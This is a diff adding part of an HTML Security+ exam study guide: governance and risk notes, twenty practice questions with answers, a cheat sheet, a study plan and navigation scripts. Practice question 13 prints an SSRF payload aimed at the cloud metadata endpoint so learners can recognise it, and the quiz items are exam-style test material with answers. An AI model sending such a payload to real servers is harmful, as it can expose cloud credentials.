+          <tr><td><b>Standards</b></td><td>mandatory specifics: password, access control, physical security, encryption</td></tr>
+          <tr><td><b>Procedures</b></td><td>step-by-step: change management, onboarding/offboarding, playbooks</td></tr>
+          <tr><td><b>Guidelines</b></td><td>recommended, optional</td></tr>
+        </table></div>
+        <p>Data roles: <b>owner</b> (accountable, classifies), <b>controller</b> (decides why and how personal data is processed), <b>processor</b> (processes it for the controller), <b>custodian/steward</b> (day-to-day care).</p>
+      </div>
+      <div class="cell">
+        <h3>2 · Risk analysis worked</h3>
+        <ul>
+          <li>Asset value $400,000; a flood would destroy 25% → <b>EF</b> 0.25 → <b>SLE</b> = $100,000.</li>
+          <li>Flood expected once in 20 years → <b>ARO</b> 0.05 → <b>ALE</b> = $5,000/year.</li>
+          <li>A $12,000/year flood barrier costs more than the expected loss, so <b>accept</b> or <b>transfer</b> (insurance).</li>
+        </ul>
+        <p>Qualitative analysis uses likelihood × impact on a heat map. The <b>risk register</b> records risks, owners, KRIs and thresholds. Appetite: expansionary, conservative or neutral. <b>Tolerance</b> is how much deviation is acceptable.</p>
+      </div>
+      <div class="cell">
+        <h3>3 · Business impact analysis</h3>
+        <div class="tbl"><table>
+          <tr><td><b>RTO</b></td><td>maximum time to restore the service</td></tr>
+          <tr><td><b>RPO</b></td><td>maximum data loss, measured in time</td></tr>
+          <tr><td><b>MTTR</b></td><td>average time to repair</td></tr>
+          <tr><td><b>MTBF</b></td><td>average time between failures (reliability)</td></tr>
+        </table></div>
+      </div>
+      <div class="cell">
+        <h3>4 · Third-party agreements</h3>
+        <div class="tbl"><table>
+          <tr><td><b>SLA</b></td><td>measurable service levels (uptime, response time)</td></tr>
+          <tr><td><b>MOU / MOA</b></td><td>intent to work together / more formal agreement</td></tr>
+          <tr><td><b>MSA</b></td><td>master terms for future work</td></tr>
+          <tr><td><b>SOW / WO</b></td><td>specific work, deliverables and timeline</td></tr>
+          <tr><td><b>NDA</b></td><td>confidentiality</td></tr>
+          <tr><td><b>BPA</b></td><td>business partnership: shares, profits, responsibilities</td></tr>
+        </table></div>
+        <p>Vendor assessment: penetration testing, <b>right-to-audit</b> clause, evidence of internal audits, independent assessments, supply chain analysis, due diligence, conflicts of interest, questionnaires, rules of engagement, ongoing monitoring.</p>
+      </div>
+      <div class="cell">
+        <h3>5 · Compliance, privacy and audits</h3>
+        <ul>
+          <li>Non-compliance consequences: fines, sanctions, reputational damage, loss of licence, contractual impacts.</li>
+          <li>Privacy: data subject rights, <b>right to be forgotten</b>, data inventory and retention, legal implications by jurisdiction.</li>
+          <li>Audits: internal (compliance, audit committee, self-assessment) vs external (regulatory, examinations, independent third party). <b>Attestation</b> = a formal statement that controls are in place.</li>
+          <li>Pen tests: physical, offensive (red), defensive (blue), integrated (purple); known, partially known or unknown environment; passive vs active reconnaissance.</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>6 · Security awareness programme</h3>
+        <ul>
+          <li><b>Phishing campaigns</b>: simulations, recognising attempts, responding to reports.</li>
+          <li><b>Anomalous behaviour</b>: risky, unexpected, unintentional.</li>
+          <li><b>User guidance</b>: policy handbooks, situational awareness, insider threat, password management, removable media, social engineering, operational security, hybrid/remote work.</li>
+          <li><b>Reporting and monitoring</b>: initial and recurring training, measure click and report rates.</li>
+        </ul>
+      </div>
+    </div>
+    <div class="trap"><b>Exam trap</b><p>An <b>MOU</b> isn't legally binding in the way a contract is; it states intent. If the scenario needs enforceable uptime guarantees with penalties, the answer is an <b>SLA</b>.</p></div>
+  </div>
+</section>
+
+
+<!-- QUIZ -->
+<section class="spread wide" id="quiz" data-name="Practice Questions">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 13 · Practice exam</div>
+    <h2>Ten exam-style questions</h2>
+    <p>Answer first, then check. Write down why each wrong option is wrong; that's where the learning is.</p>
+    <ol class="quiz">
+      <li><span class="q">1. A security guard at a reception desk is which type of control?</span><ol><li>Technical, corrective</li><li>Physical, deterrent/detective</li><li>Managerial, directive</li><li>Operational, compensating</li></ol><details><summary>Answer</summary><p><b>B.</b> Guards are physical controls that deter and detect. Some sources list guards as operational; "physical" is the best fit here.</p></details></li>
+      <li><span class="q">2. Logs show one password tried once against 800 different accounts. What attack is this?</span><ol><li>Brute force</li><li>Password spraying</li><li>Credential stuffing</li><li>Rainbow table</li></ol><details><summary>Answer</summary><p><b>B.</b> Spraying uses a few passwords against many accounts to avoid lockouts.</p></details></li>
+      <li><span class="q">3. Which control best protects card numbers so that internal systems never store the real value?</span><ol><li>Hashing</li><li>Masking</li><li>Tokenisation</li><li>Steganography</li></ol><details><summary>Answer</summary><p><b>C.</b> Tokens replace the data and are mapped back only by the secure vault.</p></details></li>
+      <li><span class="q">4. During incident response, what comes immediately after containment?</span><ol><li>Detection</li><li>Eradication</li><li>Lessons learned</li><li>Preparation</li></ol><details><summary>Answer</summary><p><b>B.</b> Contain, then eradicate, then recover.</p></details></li>
+      <li><span class="q">5. Asset value $50,000, exposure factor 40%, ARO 0.5. What is the ALE?</span><ol><li>$10,000</li><li>$20,000</li><li>$25,000</li><li>$40,000</li></ol><details><summary>Answer</summary><p><b>A.</b> SLE = 50,000 × 0.4 = 20,000; ALE = 20,000 × 0.5 = 10,000.</p></details></li>
+      <li><span class="q">6. A company buys cyber insurance for ransomware losses. Which risk response is this?</span><ol><li>Avoid</li><li>Accept</li><li>Transfer</li><li>Mitigate</li></ol><details><summary>Answer</summary><p><b>C.</b> Transfer moves the financial impact to a third party.</p></details></li>
+      <li><span class="q">7. Which should be collected first from a compromised running server?</span><ol><li>Disk image</li><li>RAM</li><li>Firewall logs</li><li>Backups</li></ol><details><summary>Answer</summary><p><b>B.</b> Memory is more volatile than disk or logs.</p></details></li>
+      <li><span class="q">8. In zero trust, which component enables, monitors and terminates connections between a subject and a resource?</span><ol><li>Policy engine</li><li>Policy enforcement point</li><li>Implicit trust zone</li><li>Threat feed</li></ol><details><summary>Answer</summary><p><b>B.</b> The PEP sits in the data plane and enforces the policy engine's decision.</p></details></li>
+      <li><span class="q">9. A company can lose no more than 15 minutes of transaction data. What does this define?</span><ol><li>RTO</li><li>MTTR</li><li>RPO</li><li>MTBF</li></ol><details><summary>Answer</summary><p><b>C.</b> RPO is about tolerable data loss; RTO is tolerable downtime.</p></details></li>
+      <li><span class="q">10. Which provides integrity, authentication and non-repudiation for an email?</span><ol><li>Symmetric encryption</li><li>Hashing alone</li><li>Digital signature</li><li>Key stretching</li></ol><details><summary>Answer</summary><p><b>C.</b> A signature uses the sender's private key over a hash of the message.</p></details></li>
+    </ol>
+  </div>
+</section>
+
+<section class="spread wide" id="quiz2" data-name="Practice Set 2">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 14 · Practice exam, set 2</div>
+    <h2>Ten harder scenario questions</h2>
+    <p>Each matches a deep-dive page. Watch for BEST and FIRST.</p>
+    <ol class="quiz">
+      <li><span class="q">11. A company keeps a manual sign-in log because an old door system can't record entries. What type of control is this?</span><ol><li>Corrective</li><li>Compensating</li><li>Deterrent</li><li>Directive</li></ol><details><summary>Answer</summary><p><b>B.</b> It replaces a control that can't be implemented.</p></details></li>
+      <li><span class="q">12. Which defeats rainbow table attacks on stored passwords?</span><ol><li>Encryption</li><li>Salting</li><li>Tokenisation</li><li>Longer RSA keys</li></ol><details><summary>Answer</summary><p><b>B.</b> Unique salts make precomputed tables useless.</p></details></li>
+      <li><span class="q">13. A request contains <code>?url=http://169.254.169.254/latest/meta-data/</code>. What attack is this?</span><ol><li>CSRF</li><li>SSRF</li><li>XSS</li><li>Directory traversal</li></ol><details><summary>Answer</summary><p><b>B.</b> It tricks the server into fetching its cloud metadata.</p></details></li>
+      <li><span class="q">14. Malware spread to hundreds of hosts overnight without user action. What is it most likely?</span><ol><li>Trojan</li><li>Virus</li><li>Worm</li><li>Logic bomb</li></ol><details><summary>Answer</summary><p><b>C.</b></p></details></li>
+      <li><span class="q">15. Which wireless authentication method requires certificates on both clients and the server?</span><ol><li>PEAP</li><li>EAP-TLS</li><li>WPA3-SAE</li><li>EAP-TTLS</li></ol><details><summary>Answer</summary><p><b>B.</b></p></details></li>
+      <li><span class="q">16. Spoofed emails appear to come from your domain. Which record tells receivers to reject messages that fail checks?</span><ol><li>SPF</li><li>DKIM</li><li>DMARC</li><li>MX</li></ol><details><summary>Answer</summary><p><b>C.</b> DMARC sets the policy (p=reject).</p></details></li>
+      <li><span class="q">17. A mobile app needs access to a user's files on another service without receiving their password. What's the best protocol?</span><ol><li>SAML</li><li>OAuth 2.0</li><li>LDAP</li><li>RADIUS</li></ol><details><summary>Answer</summary><p><b>B.</b> Delegated authorisation with tokens.</p></details></li>
+      <li><span class="q">18. Access is granted only if the user is in Finance, on a managed device, during business hours. Which model?</span><ol><li>RBAC</li><li>DAC</li><li>ABAC</li><li>MAC</li></ol><details><summary>Answer</summary><p><b>C.</b> Several attributes combine in one decision.</p></details></li>
+      <li><span class="q">19. Asset $400,000, EF 25%, ARO 0.05. What is the ALE?</span><ol><li>$5,000</li><li>$20,000</li><li>$100,000</li><li>$400,000</li></ol><details><summary>Answer</summary><p><b>A.</b> SLE $100,000 × 0.05.</p></details></li>
+      <li><span class="q">20. Which agreement specifies measurable uptime with penalties?</span><ol><li>MOU</li><li>NDA</li><li>SLA</li><li>BPA</li></ol><details><summary>Answer</summary><p><b>C.</b></p></details></li>
+    </ol>
+  </div>
+</section>
+
+<section class="spread wide" id="cheat" data-name="Cheat Sheet">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 15 · One-page review</div>
+    <h2>Security+ cheat sheet</h2>
+    <p>Pairs that are easy to mix up, side by side.</p>
+    <div class="deep">
+      <div class="cell"><h3>Concepts</h3><ul><li>Hash = integrity · signature = non-repudiation</li><li>Encrypt to receiver's public key</li><li>Sign with your private key</li><li>Salt beats rainbow tables</li><li>OCSP live · CRL list</li></ul></div>
+      <div class="cell"><h3>Threats</h3><ul><li>Worm self-spreads · virus needs a user</li><li>Spraying many accounts · brute force one</li><li>Evil twin = fake AP · rogue AP = unauthorised</li><li>SSRF server fetches · CSRF browser sends</li><li>Fileless = memory + built-in tools</li></ul></div>
+      <div class="cell"><h3>Architecture</h3><ul><li>IDS alerts · IPS blocks (inline)</li><li>AH integrity · ESP encryption</li><li>Hot / warm / cold sites</li><li>Fail-open availability · fail-closed security</li><li>Tokenise = reversible via vault</li></ul></div>
+      <div class="cell"><h3>Operations</h3><ul><li>SPF senders · DKIM signature · DMARC policy</li><li>OAuth authz · OIDC authn · SAML XML SSO</li><li>EAP-TLS = certs both sides</li><li>Contain → eradicate → recover</li><li>RAM before disk</li></ul></div>
+      <div class="cell"><h3>Governance</h3><ul><li>SLE = AV × EF · ALE = SLE × ARO</li><li>RPO data · RTO time</li><li>Insurance = transfer</li><li>SLA enforceable · MOU intent</li><li>Controller decides · processor acts</li></ul></div>
+      <div class="cell"><h3>Exam</h3><ul><li>Max 90 questions, 90 minutes</li><li>Pass 750 of 900</li><li>Flag PBQs, return later</li><li>BEST, FIRST, MOST</li><li>Valid 3 years, 50 CEUs</li></ul></div>
+    </div>
+  </div>
+</section>
+
+
+<!-- PLAN -->
+<section class="spread" id="plan" data-name="Study Plan &amp; Exam Day">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="An eight-week Security+ study plan with weekly topics, and the exam-day pacing strategy for PBQs">
+      <text x="240" y="28" text-anchor="middle" class="lbl">An 8-week plan (≈8 hrs/week)</text>
+      <rect x="20" y="44" width="210" height="40" rx="6" class="k fc"/><text x="125" y="69" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Wk 1 · concepts + crypto</text>
+      <rect x="250" y="44" width="210" height="40" rx="6" class="k fr"/><text x="355" y="69" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Wk 2–3 · threats &amp; attacks</text>
+      <rect x="20" y="92" width="210" height="40" rx="6" class="k fg"/><text x="125" y="117" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Wk 4 · architecture</text>
+      <rect x="250" y="92" width="210" height="40" rx="6" class="k fm"/><text x="355" y="117" text-anchor="middle" class="sm">Wk 5–6 · operations</text>
+      <rect x="20" y="140" width="210" height="40" rx="6" class="k fv"/><text x="125" y="165" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Wk 7 · governance &amp; risk</text>
+      <rect x="250" y="140" width="210" height="40" rx="6" class="k fi"/><text x="355" y="165" text-anchor="middle" class="sm on" style="fill:var(--leaf)">Wk 8 · mocks + PBQ drills</text>
+      <rect x="20" y="204" width="440" height="152" rx="8" class="k fpa"/>
+      <text x="36" y="228" class="lbl">Exam-day pacing (90 min)</text>
+      <text x="36" y="252" class="sm">0–2 min: read all PBQs, flag them, skip</text>
+      <text x="36" y="274" class="sm">2–55 min: multiple choice at ~40 s each</text>
+      <text x="36" y="296" class="sm">55–85 min: return to PBQs, partial credit possible</text>
+      <text x="36" y="318" class="sm">85–90 min: review flagged; never leave a blank</text>
+      <text x="36" y="340" class="sm">look for the BEST answer, not just a true one</text>
+    </svg>
+    <div class="caption">PLATE 7 — Eight steady weeks, then a plan for the clock on exam day.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 16 · Plan &amp; exam day</div>
+    <h2>Study smart, then pass calmly</h2>
+    <ol>
+      <li><b>Get the objectives PDF</b> for your exam version from CompTIA and tick each line off (the Contents map does this too).</li>
+      <li><b>Use one main course and one practice question bank.</b> More sources tend to cause confusion.</li>
+      <li><b>Lab where you can:</b> run a SIEM (e.g. Wazuh or Security Onion), scan a VM with OpenVAS, read your own firewall logs.</li>
+      <li><b>Learn the acronym list</b> at the end of the objectives with flashcards.</li>
+    </ol>
+    <h3>Exam-day technique</h3>
+    <ul>
+      <li>Watch for qualifiers: BEST, FIRST, MOST likely. Several answers may be true; pick the one that best fits the scenario.</li>
+      <li>If the question mentions cost, choose the cheapest option that works. If it mentions compliance, choose the auditable option.</li>
+      <li>"First" in incident questions usually means follow the process: identify or contain before eradicating.</li>
+    </ul>
+    <div class="mem"><b>Memory hooks</b>Hash = integrity · signature = non-repudiation · spraying = many accounts · tokenise = vault · RAM before disk · RPO data, RTO time · ALE = SLE × ARO · insurance = transfer.</div>
+    <div class="say"><b>After you pass</b><p>Security+ is valid for 3 years. Next: CySA+ (blue team), PenTest+ (red team), or CISSP once you have the experience.</p></div>
+  </div>
+</section>
+
+<div class="pager">
+  <button id="prev" type="button">← Back</button>
+  <span class="folio" id="folio"></span>
+  <button id="next" type="button">Turn page →</button>
+</div>
+</div>
+
+<script>
+(function(){
+  document.documentElement.classList.add('js');
+  var pages=[].slice.call(document.querySelectorAll('.spread'));
+  var tabs=document.getElementById('tabs'), i=0;
+  pages.forEach(function(p,n){
+    var a=document.createElement('a'); a.href='#'+p.id; a.textContent=(n?n+'. ':'')+p.dataset.name;
+    a.onclick=function(e){e.preventDefault();go(n)}; tabs.appendChild(a);
+  });
+  function go(n){
+    i=Math.max(0,Math.min(pages.length-1,n));
+    pages.forEach(function(p,k){p.classList.toggle('on',k===i)});
+    [].forEach.call(tabs.children,function(a,k){a.setAttribute('aria-current',k===i?'true':'false')});
+    document.getElementById('prev').disabled=i===0;
+    document.getElementById('next').disabled=i===pages.length-1;
+    document.getElementById('folio').textContent='page '+i+' of '+(pages.length-1);
+    try{history.replaceState(null,'','#'+pages[i].id)}catch(e){}
+    window.scrollTo({top:0});
+  }
+  document.getElementById('prev').onclick=function(){go(i-1)};
+  document.getElementById('next').onclick=function(){go(i+1)};
+  document.addEventListener('keydown',function(e){if(e.key==='ArrowRight')go(i+1);if(e.key==='ArrowLeft')go(i-1)});
+  var h=location.hash.slice(1), s=pages.findIndex(function(p){return p.id===h});
+  go(s<0?0:s);
+})();
+</script>
+
+<!-- TOCJS:BEGIN -->
+<script>
+(function(){
+  var toc=document.getElementById('contents'); if(!toc) return;
+  var first=document.querySelector('.spread'), num=0;
+  [].forEach.call(document.querySelectorAll('nav.tabs a'),function(a){
+    var p=document.getElementById(a.getAttribute('href').slice(1));
+    if(!p||p===first||p.dataset.example) return;
+    if(p===toc){a.textContent='\u2630 Contents';return;}
+    a.textContent=(++num)+'. '+a.textContent.replace(/^\d+\.\s*/,'');
+  });
+  function tab(id){return document.querySelector('nav.tabs a[href="#'+id+'"]');}
+  toc.addEventListener('click',function(e){
+    var g=e.target.closest('[data-goto]');
+    if(g){e.preventDefault();var t=tab(g.dataset.goto);if(t)t.click();return;}
+    var s=e.target.closest('[data-stage]');
+    if(s){var el=toc.querySelector('.toc-part.lv-'+s.dataset.stage);if(el)el.scrollIntoView({behavior:'smooth',block:'start'});}
+  });
+  var KEY='pb-toc:'+document.title, boxes=[].slice.call(toc.querySelectorAll('ul.topics input')), saved={};
+  try{saved=JSON.parse(localStorage.getItem(KEY)||'{}')||{};}catch(e){}
+  function paint(){
+    var done=0;
+    boxes.forEach(function(b){if(b.checked)done++;});
+    toc.querySelector('.toc-progress .bar i').style.width=(boxes.length?100*done/boxes.length:0)+'%';
+    toc.querySelector('.toc-progress .n').textContent=done+' of '+boxes.length+' topics mastered';
+    [].forEach.call(toc.querySelectorAll('.toc-part'),function(p){
+      var bs=p.querySelectorAll('ul.topics input'),d=0;
+      [].forEach.call(bs,function(b){if(b.checked)d++;});
+      p.querySelector('.cnt').textContent=d+'/'+bs.length;
+    });
+  }
+  boxes.forEach(function(b){
+    b.checked=!!saved[b.dataset.k];
+    b.addEventListener('change',function(){
+      if(b.checked)saved[b.dataset.k]=1;else delete saved[b.dataset.k];
+      try{localStorage.setItem(KEY,JSON.stringify(saved));}catch(e){}
+      paint();
+    });
+  });
+  toc.querySelector('.toc-reset').onclick=function(){
+    if(!confirm('Clear all ticks in this book?'))return;
+    saved={};boxes.forEach(function(b){b.checked=false;});
+    try{localStorage.removeItem(KEY);}catch(e){}
+    paint();
+  };
+  paint();
+})();
+</script>
+<!-- TOCJS:END -->
+</body></html>
